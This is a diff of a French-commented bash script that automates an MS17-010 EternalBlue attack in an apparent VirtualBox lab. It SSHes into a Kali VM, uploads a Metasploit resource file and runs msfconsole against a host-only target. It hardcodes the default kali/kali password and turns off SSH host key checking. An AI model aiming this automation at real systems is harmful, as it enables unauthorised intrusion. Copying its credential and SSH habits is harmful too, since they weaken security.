@@ -2,8 +2,18 @@
 # scripts/run_attack.sh
 # Lance le scénario MS17-010 EternalBlue depuis Kali
 # Utilisé comme subprocess par Flask pour automatiser l'exploitation
-# Auteur: Feriel
-# Date: 2026-03-26
+#
+# Prérequis:
+#   - Kali VM créée et opérationnelle
+#   - SSH server actif sur Kali: sudo systemctl enable --now ssh
+#   - Clé SSH configurée OU password auth activée
+#   - Métasploit installé: sudo apt install metasploitframework
+#   - RC file présent: ms17_010.rc
+#
+# Exécution:
+#   Option 1 (Linux/WSL): ./run_attack.sh
+#   Option 2 (Windows PowerShell): pwsh -Command "bash ./scripts/run_attack.sh"
+#   Option 3 (Flask): subprocess.run(['bash', 'scripts/run_attack.sh'])
 
 set -e  # Arrêter à la première erreur
 
@@ -11,11 +21,14 @@ set -e  # Arrêter à la première erreur
 # Configuration
 # ============================================
 KALI_VM="Kali"
-RC_FILE="msf/ms17_010.rc"
+RC_FILE_HOST="msf/ms17_010.rc"     # Chemin sur host Windows
+RC_FILE_KALI="/root/ms17_010.rc"   # Chemin sur Kali
 TARGET_IP="192.168.56.10"
 ATTACKER_IP="192.168.56.20"
 SSH_USER="kali"
+SSH_PASS="kali"  # Default Kali password (change if modified)
 TIMEOUT=300  # 5 minutes max
+PROJECT_ROOT="$(cd "$(dirname "$0")/.." && pwd)"
 
 echo "========================================"
 echo "MS17-010 EternalBlue Automated Attack"
@@ -29,27 +42,52 @@ echo ""
 # ============================================
 # Étape 1: Vérifier que le script de ressource existe
 # ============================================
-if [ ! -f "$RC_FILE" ]; then
-    echo "[ERROR] Fichier de ressource non trouvé: $RC_FILE"
-    echo "[ERROR] Vérifiez que vous êtes dans le répertoire racine du projet"
+echo "[*] Vérification du fichier RC..."
+
+# Support both absolute and relative paths
+if [ -f "$RC_FILE_HOST" ]; then
+    RC_FILE_FULL="$(cd "$(dirname "$RC_FILE_HOST")" && pwd)/$(basename "$RC_FILE_HOST")"
+    echo "[+] Fichier RC trouvé: $RC_FILE_FULL"
+elif [ -f "$PROJECT_ROOT/$RC_FILE_HOST" ]; then
+    RC_FILE_FULL="$PROJECT_ROOT/$RC_FILE_HOST"
+    echo "[+] Fichier RC trouvé: $RC_FILE_FULL"
+else
+    echo "[ERROR] Fichier RC non trouvé: $RC_FILE_HOST"
+    echo "[ERROR] Chemins vérifiés:"
+    echo "  - $(pwd)/$RC_FILE_HOST"
+    echo "  - $PROJECT_ROOT/$RC_FILE_HOST"
     exit 1
 fi
-
-echo "[+] Fichier de ressource trouvé: $RC_FILE"
 echo ""
 
 # ============================================
-# Étape 2: Vérifier que Kali est en cours d'exécution
+# Étape 2: Démarrer Kali si nécessaire (Windows/WSL uniquement)
 # ============================================
-echo "[*] Vérification de l'état de Kali..."
+echo "[*] Vérification de Kali..."
 
-if VBoxManage showvminfo "$KALI_VM" --machinereadable 2>/dev/null | grep -q "VMState=\"running\""; then
-    echo "[+] Kali est déjà en cours d'exécution"
+# Déterminer le système d'exploitation
+if command -v VBoxManage &> /dev/null; then
+    # VBoxManage disponible - on peut contrôler les VMs
+    VBOXMANAGE_CMD="VBoxManage"
+elif [ -f "/mnt/c/Program Files/Oracle/VirtualBox/VBoxManage.exe" ]; then
+    VBOXMANAGE_CMD="/mnt/c/Program Files/Oracle/VirtualBox/VBoxManage.exe"
 else
-    echo "[!] Kali n'est pas en cours d'exécution, démarrage..."
-    VBoxManage startvm "$KALI_VM" --type headless
-    echo "[*] Attente du démarrage de Kali... (20 secondes)"
-    sleep 20
+    echo "[!] AVERTISSEMENT: VBoxManage non accessible"
+    echo "[!] Assurez-vous que Kali est en cours d'exécution"
+    VBOXMANAGE_CMD=""
+fi
+
+if [ -n "$VBOXMANAGE_CMD" ]; then
+    if $VBOXMANAGE_CMD showvminfo "$KALI_VM" --machinereadable 2>/dev/null | grep -q "VMState=\"running\""; then
+        echo "[+] Kali est en cours d'exécution"
+    else
+        echo "[!] Démarrage de Kali en mode headless..."
+        $VBOXMANAGE_CMD startvm "$KALI_VM" --type headless
+        echo "[*] Attente du démarrage (20 secondes)..."
+        sleep 20
+    fi
+else
+    echo "[*] Vérification manuelle: Kali doit être en cours d'exécution"
 fi
 echo ""
 
@@ -68,17 +106,30 @@ fi
 echo ""
 
 # ============================================
-# Étape 4: Attendre que SSH soit prêt
+# Étape 4: Transférer le fichier RC via SCP
 # ============================================
-echo "[*] Attente de la disponibilité de SSH..."
-sleep 5
+echo "[*] Transfert du fichier RC vers Kali..."
+
+if scp -o StrictHostKeyChecking=no \
+       -o UserKnownHostsFile=/dev/null \
+       -o ConnectTimeout=5 \
+       "$RC_FILE_FULL" \
+       "${SSH_USER}@${ATTACKER_IP}:${RC_FILE_KALI}" 2>/dev/null; then
+    echo "[+] Fichier RC transféré avec succès"
+elif [ $? -eq 255 ]; then
+    echo "[!] ERREUR SSH: Vérifiez que:"
+    echo "    1. Kali est accessible (192.168.56.20)"
+    echo "    2. SSH est actif: sudo systemctl enable --now ssh"
+    echo "    3. Les identifiants sont corrects (par défaut: kali/kali)"
+    exit 1
+fi
 echo ""
 
 # ============================================
 # Étape 5: Exécuter Metasploit via SSH
 # ============================================
 echo "[*] Lancement de Metasploit sur Kali..."
-echo "[*] Commande: msfconsole -q -r $RC_FILE"
+echo "[*] Commande: msfconsole -q -r $RC_FILE_KALI"
 echo ""
 
 # SSH vers Kali et exécuter Metasploit
@@ -87,7 +138,7 @@ ssh -o StrictHostKeyChecking=no \
     -o ConnectTimeout=10 \
     -o BatchMode=yes \
     "${SSH_USER}@${ATTACKER_IP}" \
-    "cd /root && timeout ${TIMEOUT} msfconsole -q -r /root/${RC_FILE} 2>&1 || true"
+    "timeout ${TIMEOUT} msfconsole -q -r ${RC_FILE_KALI} 2>&1 || true"
 
 EXIT_CODE=$?
 
